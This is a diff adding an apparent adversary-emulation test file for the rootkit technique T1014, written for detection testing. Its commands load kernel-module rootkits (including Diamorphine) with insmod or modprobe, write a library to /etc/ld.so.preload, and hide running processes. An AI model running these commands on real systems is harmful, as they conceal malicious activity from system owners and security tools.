@@ -1,0 +1,31 @@
+{
+  "ID": "T1014",
+  "Title": "Rootkit",
+  "Description": "This technique loads a rootkit to hide the presence of programs, files, network connections, and other malicious activity from the operating system and security tools.",
+  "atomic_tests": [
+    {
+      "title": "Loadable Kernel Module based Rootkit",
+      "auto_generated_guid": "dfb50072-e45a-4c75-a17e-a484809c8553",
+      "description": "Loads a Linux kernel module rootkit using insmod.",
+      "command": "sudo insmod #{rootkit_path}/#{rootkit_name}.ko"
+    },
+    {
+      "title": "Loadable Kernel Module based Rootkit",
+      "auto_generated_guid": "75483ef8-f10f-444a-bf02-62eb0e48db6f",
+      "description": "Loads a Linux kernel module rootkit using modprobe.",
+      "command": "sudo modprobe #{rootkit_name}"
+    },
+    {
+      "title": "dynamic-linker based rootkit (libprocesshider)",
+      "auto_generated_guid": "1338bf0c-fd0c-48c0-9e65-329f18e2c0d3",
+      "description": "Uses libprocesshider via ld.so.preload to hide a running process from process-listing tools.",
+      "command": "echo #{library_path} | tee -a /etc/ld.so.preload\n/usr/local/bin/evil_script.py localhost -c 10 >/dev/null & pgrep -l evil_script.py || echo \"process hidden\""
+    },
+    {
+      "title": "Loadable Kernel Module based Rootkit (Diamorphine)",
+      "auto_generated_guid": "0b996469-48c6-46e2-8155-a17f8b6c2247",
+      "description": "Loads the Diamorphine kernel module rootkit and uses it to hide a running process.",
+      "command": "sudo modprobe #{rootkit_name}\nping -c 10 localhost >/dev/null & TARGETPID=\"$!\"\nps $TARGETPID\nkill -31 $TARGETPID\nps $TARGETPID || echo \"process ${TARGETPID} hidden\""
+    }
+  ]
+}
